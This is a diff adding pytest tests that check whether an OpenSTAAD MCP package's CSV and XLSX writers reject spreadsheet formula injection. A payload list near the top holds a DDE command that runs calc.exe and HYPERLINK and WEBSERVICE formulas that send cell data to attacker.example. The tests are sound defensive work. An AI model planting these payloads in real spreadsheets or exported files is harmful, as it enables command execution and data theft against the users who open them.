@@ -11,6 +11,15 @@ from openpyxl.worksheet.worksheet import Worksheet
 
 from openstaad_mcp.file_io import CSVWriter, write_output_file
 from openstaad_mcp.file_io.path_validator import FileIOError
+from openstaad_mcp.file_io.writers import BaseWriter, XLSXWriter
+
+_FORMULA_PAYLOADS = [
+    "=cmd|'/c calc.exe'!A0",
+    "@SUM(1+9)",
+    '=HYPERLINK("http://attacker.example/?d="&A1,"results")',
+    '=WEBSERVICE("http://attacker.example/?d="&A1)',
+]
+_WRITERS = [(CSVWriter, "out.csv"), (XLSXWriter, "out.xlsx")]
 
 # ═══════════════════════════════════════════════════════════════════════════
 # CSV Write
@@ -130,3 +139,61 @@ class TestOutputSummary:
         assert summary["rows_written"] == 2
         assert summary["columns"] == ["Member", "Fx"]
         assert len(summary["sample_rows"]) == 2
+
+
+# ═══════════════════════════════════════════════════════════════════════════
+# Formula injection: writers validate on their own
+# ═══════════════════════════════════════════════════════════════════════════
+
+
+def _assert_nothing_written(tmp_path: Path) -> None:
+    assert list(tmp_path.iterdir()) == []
+
+
+class TestWriterFormulaInjection:
+    @pytest.mark.parametrize("payload", _FORMULA_PAYLOADS)
+    @pytest.mark.parametrize(("writer_cls", "name"), _WRITERS)
+    def test_payload_in_body_rejected(self, tmp_path: Path, writer_cls: type[BaseWriter], name: str, payload: str):
+        with pytest.raises(FileIOError) as exc_info:
+            writer_cls(tmp_path / name).write([["h", "x"], [payload, "ok"]])
+        assert exc_info.value.code == "INVALID_RETURN_SHAPE"
+        _assert_nothing_written(tmp_path)
+
+    @pytest.mark.parametrize("payload", _FORMULA_PAYLOADS)
+    @pytest.mark.parametrize(("writer_cls", "name"), _WRITERS)
+    def test_payload_in_header_rejected(self, tmp_path: Path, writer_cls: type[BaseWriter], name: str, payload: str):
+        with pytest.raises(FileIOError) as exc_info:
+            writer_cls(tmp_path / name).write([[payload], ["ok"]])
+        assert exc_info.value.code == "INVALID_RETURN_SHAPE"
+        _assert_nothing_written(tmp_path)
+
+    @pytest.mark.parametrize("payload", _FORMULA_PAYLOADS)
+    def test_payload_in_multi_sheet_xlsx_rejected(self, tmp_path: Path, payload: str):
+        data = {"S1": {"columns": ["h"], "rows": [[payload]]}}
+        with pytest.raises(FileIOError) as exc_info:
+            XLSXWriter(tmp_path / "out.xlsx").write(data)
+        assert exc_info.value.code == "INVALID_RETURN_SHAPE"
+        _assert_nothing_written(tmp_path)
+
+    def test_multi_sheet_rejected_by_csv_writer(self, tmp_path: Path):
+        with pytest.raises(FileIOError) as exc_info:
+            CSVWriter(tmp_path / "out.csv").write({"S1": {"columns": ["h"], "rows": [["ok"]]}})
+        assert exc_info.value.code == "SHAPE_EXTENSION_MISMATCH"
+        _assert_nothing_written(tmp_path)
+
+    def test_rejected_write_keeps_existing_file(self, tmp_path: Path):
+        p = tmp_path / "out.csv"
+        p.write_text("old", encoding="utf-8")
+        with pytest.raises(FileIOError):
+            CSVWriter(p).write([["h"], [_FORMULA_PAYLOADS[0]]], overwrite=True)
+        assert p.read_text(encoding="utf-8") == "old"
+        assert list(tmp_path.glob(".~omcp_*")) == []
+
+    def test_xlsx_legitimate_strings_are_plain_strings(self, tmp_path: Path):
+        p = tmp_path / "out.xlsx"
+        XLSXWriter(p).write([["Member", "Status"], [1, "OK"], [2, "a=b"]])
+        ws = openpyxl.load_workbook(p).active
+        assert isinstance(ws, Worksheet)
+        string_cells = [c for row in ws.iter_rows() for c in row if isinstance(c.value, str)]
+        assert len(string_cells) == 4
+        assert all(c.data_type == "s" for c in string_cells)
